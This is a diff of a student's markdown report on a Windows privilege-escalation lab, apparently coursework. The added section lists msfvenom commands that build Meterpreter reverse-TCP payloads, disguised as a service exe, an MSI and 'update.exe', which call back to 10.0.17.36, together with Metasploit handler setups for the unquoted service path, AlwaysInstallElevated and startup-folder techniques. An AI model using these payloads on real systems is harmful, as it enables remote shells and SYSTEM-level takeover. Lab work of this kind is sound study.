@@ -43,9 +43,7 @@ This is where the output was saved and what the curated system information secti
 
 <img width="610" height="410" alt="winpeas-output-systeminfo" src="https://github.com/user-attachments/assets/597283af-234f-4d6d-bcef-c8bea3c2e581" />
 
-**Color-coded output summary:**
 
-*[TODO: screenshot showing a stretch of the categorized RED/YELLOW/GREEN findings — not yet captured]*
 
 ### Questions to Answer
 
@@ -459,13 +457,48 @@ run
 
 [#exploitation-proof--3-of-10-vulnerabilities-to-system](#exploitation-proof--3-of-10-vulnerabilities-to-system)
 
-*[TODO: video showing `whoami` as champuser, exploiting the vulnerability, then `whoami` again showing SYSTEM — not yet recorded]*
 
-Vulnerabilities exploited for this task:
+https://github.com/user-attachments/assets/03648594-2e67-4f89-8591-a32218964334
 
-1. *[TODO]*
-2. *[TODO]*
-3. *[TODO]*
+
+
+##Vulnerabilities exploited for this task:
+
+Before running make sure msf is updated 
+msfconsole -q
+
+###Unquoted Service path
+
+ Msfvenom -p windows/meterpreter/reverse_tcp LHOST=10.0.17.36 LPORT=8000 -f exe-service > Vulnerable.exe
+
+msf6 > use exploit/multi/handler
+msf6 exploit(multi/handler) > set payload windows/meterpreter/reverse_tcp
+msf6 exploit(multi/handler) > set LHOST 10.0.17.36
+msf6 exploit(multi/handler) > set LPORT 8000
+msf6 exploit(multi/handler) > show options
+msf6 exploit(multi/handler) > exploit -j
+
+###Always install Elevated
+Msfvenom -p windows/meterpreter/reverse_tcp LHOST=10.0.17.36 LPORT=8001 -f msi > payload.msi
+
+msf6 > use exploit/multi/handler
+msf6 exploit(multi/handler) > set payload windows/meterpreter/reverse_tcp
+msf6 exploit(multi/handler) > set LHOST 10.0.17.36
+msf6 exploit(multi/handler) > set LPORT 8001
+msf6 exploit(multi/handler) > show options
+msf6 exploit(multi/handler) > exploit -j
+
+
+###Startup Folder
+Msfvenom -p windows/meterpreter/reverse_tcp LHOST=10.0.17.36 LPORT=8002 -f exe > update.exe
+
+msf6 > use exploit/multi/handler
+msf6 exploit(multi/handler) > set payload windows/meterpreter/reverse_tcp
+msf6 exploit(multi/handler) > set LHOST 10.0.17.36
+msf6 exploit(multi/handler) > set LPORT 8002
+msf6 exploit(multi/handler) > show options
+msf6 exploit(multi/handler) > exploit -j
+
 
 ## Reflection
 
@@ -473,10 +506,11 @@ Vulnerabilities exploited for this task:
 
 **What did you like the most about this assignment?**
 
-*[TODO]*
+It was interesting to find out how easily windows can be exploited, this has opened my eyes to learn more about different exploits and ways to gain elevation. Learning the actual function of each command and what it does. Im excited to learn how to make scripts and do everything remotely without even touching the Windows machine physically. 
 
 **What did you like the least about this assignment?**
+Working on a slow machine with a small amount of cores and ram was not my favorite, it was slow if I had to boot anything and it felt like I was spending more time on things loading than actually learning.
 
-*[TODO]*
+
 
 
